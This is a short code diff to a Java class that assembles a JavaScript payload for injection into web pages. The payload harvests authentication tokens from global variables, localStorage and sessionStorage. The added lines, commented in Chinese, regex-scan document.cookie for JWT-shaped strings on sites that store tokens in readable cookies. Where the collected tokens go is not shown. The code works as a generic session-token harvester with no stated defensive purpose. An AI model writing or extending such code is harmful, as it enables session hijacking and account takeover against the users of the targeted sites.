@@ -171,6 +171,9 @@ public final class Repo {
         b.append("else if(w.charAt(0)==='{'||w.charAt(0)==='[')dig(w,d+1);}\n");
         b.append("else if(w&&typeof w==='object'){dig(w,d+1);}}}\n");
         b.append("try{var hk=window.__ac_tk||sessionStorage.getItem('__ac_hk');if(hk)add(hk);}catch(e){}\n");
+        // 有的站点把令牌写在 Cookie 里（非 HttpOnly），document.cookie 能读到
+        b.append("try{var ck=document.cookie||'';var re=/eyJ[A-Za-z0-9_\\-]{8,}\\.[A-Za-z0-9_\\-]{8,}\\.[A-Za-z0-9_\\-]{4,}/g,mm;\n");
+        b.append("while((mm=re.exec(ck)))add(mm[0]);}catch(e){}\n");
         b.append("try{for(var i=0;i<localStorage.length;i++){dig(localStorage.getItem(localStorage.key(i)),0);}}catch(e){}\n");
         b.append("try{for(var i=0;i<sessionStorage.length;i++){dig(sessionStorage.getItem(sessionStorage.key(i)),0);}}catch(e){}\n");
         b.append("try{for(var i=0;i<localStorage.length;i++){var v=localStorage.getItem(localStorage.key(i))||'';\n");
